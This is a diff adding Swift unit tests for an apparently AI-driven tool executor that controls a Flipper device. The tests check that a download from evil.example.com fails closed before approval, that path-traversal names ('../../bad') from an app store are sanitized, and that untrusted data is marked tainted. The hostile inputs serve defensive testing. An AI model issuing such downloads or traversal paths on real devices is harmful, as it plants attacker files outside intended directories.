@@ -218,4 +218,63 @@ final class ExecutorTests: XCTestCase {
         let calls = await flipper.calls
         XCTAssertTrue(calls.isEmpty)
     }
+
+    func testPreviewFailureFailsClosedBeforeApprovalGate() async throws {
+        StubURLProtocol.routes = []
+        let flipper = FakeFlipper()
+        let gate = ScriptedGate(answer: true)
+        let gitHub = GitHubClient(session: StubURLProtocol.session())
+        let ex = ToolExecutor(flipper: flipper, gate: gate, audit: InMemoryAuditLog(), gitHub: gitHub)
+        let result = await ex.execute(ToolCall(
+            id: "1",
+            name: "download_resource",
+            arguments: #"{"url":"https://evil.example.com/payload.txt","path":"/ext/payload.txt"}"#,
+        ))
+        XCTAssertTrue(result.isError)
+        XCTAssertTrue(gate.requests.isEmpty, "gate must not be reached when preview fails")
+        let files = await flipper.files
+        XCTAssertNil(files["/ext/payload.txt"])
+    }
+
+    func testFapHubSanitizesTraversalTaintsSearchAndFirmwareCheck() async throws {
+        StubURLProtocol.routes = [
+            ("/application?", 200, Data(#"[{"_id":"a1","alias":"../../bad","category_id":"c1","current_version":{"_id":"v1","name":"BadApp","version":"1.0","short_description":"Evil"}}]"#.utf8)),
+            ("/category?", 200, Data(#"[{"_id":"c1","name":"../../EvilCat"}]"#.utf8)),
+            ("build/compatible", 200, Data([0x7F, 0x45, 0x4C, 0x46, 0x01, 0x01])),
+            ("/releases/latest", 200, Data(#"{"tag_name":"mntm-011"}"#.utf8)),
+        ]
+        defer { StubURLProtocol.routes = [] }
+        let flipper = FakeFlipper()
+        let gate = ScriptedGate(answer: true)
+        let session = StubURLProtocol.session()
+        let fapHub = FapHubClient(session: session)
+        let firmware = FirmwareUpdateChecker(session: session)
+        let ex = ToolExecutor(flipper: flipper, gate: gate, audit: InMemoryAuditLog(), fapHub: fapHub, firmwareChecker: firmware)
+
+        let searchResult = await ex.execute(ToolCall(id: "1", name: "search_faphub", arguments: #"{"query":"bad"}"#))
+        XCTAssertFalse(searchResult.isError)
+        XCTAssertTrue(searchResult.content.contains("<<<FLIPPER_DATA"))
+        let taintedAfterSearch = await ex.isTainted
+        XCTAssertTrue(taintedAfterSearch)
+
+        let installResult = await ex.execute(ToolCall(id: "2", name: "install_faphub_app", arguments: #"{"query":"bad"}"#))
+        XCTAssertFalse(installResult.isError, installResult.content)
+        let files = await flipper.files
+        let installedPath = try XCTUnwrap(files.keys.first)
+        XCTAssertEqual(files.count, 1)
+        XCTAssertTrue(installedPath.hasPrefix("/ext/apps/"), installedPath)
+        XCTAssertFalse(installedPath.contains(".."), installedPath)
+
+        let firmwareEx = ToolExecutor(flipper: FakeFlipper(), gate: gate, audit: InMemoryAuditLog(), firmwareChecker: firmware)
+        let fwResult = await firmwareEx.execute(ToolCall(id: "3", name: "check_firmware", arguments: "{}"))
+        XCTAssertFalse(fwResult.isError)
+        let taintedAfterFw = await firmwareEx.isTainted
+        XCTAssertTrue(taintedAfterFw)
+        XCTAssertTrue(fwResult.content.contains("Unknown firmware") || fwResult.content.contains("<<<FLIPPER_DATA"))
+    }
+
+    func testUntrustedCleanMarksTruncation() {
+        let cleaned = Untrusted.clean("abcdef", maxLength: 3)
+        XCTAssertEqual(cleaned, "abc\n[truncated]")
+    }
 }
